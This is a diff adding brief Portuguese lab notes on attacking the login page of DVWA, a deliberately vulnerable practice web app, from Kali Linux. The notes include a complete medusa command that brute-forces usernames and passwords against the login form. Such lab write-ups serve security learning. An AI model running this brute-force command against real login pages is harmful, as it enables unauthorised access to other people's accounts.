@@ -1,0 +1,18 @@
+Teste Web:
+
+Primeiro, no servidor vulnerável de teste, usei o ifconfig para localizar o IP do alvo de teste.
+
+No Kali Linux, fiz login no site DVWA usando a URL: IP/dvwa/login.php.
+
+Abri a opção de desenvolvedor do site usando F12.
+
+Realizei um teste com usuário e senha aleatórios para verificar a resposta do site à falha de login.
+
+echo -e "wordlists" > wordlists.txt — Para criação das listas de usuários e senhas comuns.
+
+medusa -h IP -U users.txt -P pass.txt -M http \
+  -m PAGE:'/dvwa/login.php' \
+  -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+  -m FAIL:'Login failed' -t 6
+
+— Usado para quebra de usuário e senha por força bruta. Após isso, basta realizar o login com o usuário e a senha descobertos.
